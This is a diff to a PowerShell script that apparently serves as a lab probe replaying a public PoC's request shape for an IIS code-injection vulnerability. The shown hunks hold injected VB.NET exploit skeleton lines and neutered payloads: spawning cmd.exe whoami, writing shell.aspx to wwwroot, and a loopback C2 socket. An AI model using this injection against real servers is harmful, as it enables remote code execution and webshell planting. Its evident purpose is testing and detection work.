@@ -1,3 +1,4 @@
+
 # probe-nemesiis.ps1 - DE-FANGED NemesIIS (CVE-2026-142748) probe, scenario E (issue #35).
 # SBOB-DEMO: replays the public PoC REQUEST SHAPE (dinosn/CVE-2026-142748 poc.py,
 # the shape Huntress saw in the wild): a single GET whose URL path breaks out of
@@ -56,7 +57,7 @@ function Enc([string]$s) {
 $payloads = @{
   'b1-shell'   = @('System.Diagnostics.Process.Start(' + (V 'cmd.exe') + ',' + (V 'whoami') + ')',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b1-shell.marker.txt') + ',' + (V 'SBOB-DEMO-b1 shell-spawn') + ')')
-  'b2-webshell'= @('System.IO.File.WriteAllText(' + (V 'C:\inetpub\wwwroot\shell.aspx') + ',' + (V '<%-- SBOB-DEMO b2 watermark, loopback-only --%>') + ')',
+  'b2-webshell'= @('System.IO.File.WriteAllText(' + (V 'C:\inetpub\wwwroot\shell.aspx') + ',' + (V 'SBOB-DEMO b2 watermark (loopback-only)') + ')',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b2-webshell.marker.txt') + ',' + (V 'SBOB-DEMO-b2') + ')')
   'b3-c2'      = @('Dim c=New System.Net.Sockets.TcpClient(' + (V '127.0.0.1') + ',8443):c.Close()',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b3-c2.marker.txt') + ',' + (V 'SBOB-DEMO-b3 loopback-sink') + ')')
@@ -74,7 +75,7 @@ foreach ($line in $payload) {
 # --- the injected VB.NET (skeleton per the public PoC; payload in Shared Sub New)
 $body = @(
   ':' + $RQ + ',1)'
-  '#If P=0'
+  '#If P=0 Then'
   'End Sub'
   'Shared Sub New'
   'Dim r=HttpContext.Current.Response'
@@ -84,7 +85,7 @@ $body = @(
   'End Sub'
   'Sub R(__ctrl)'
   '#Const P=1'
-  '#EndIf'
+  '#End If'
 )
 $enc = ($body | ForEach-Object { Enc $_ }) -join '%E2%80%A8'
 
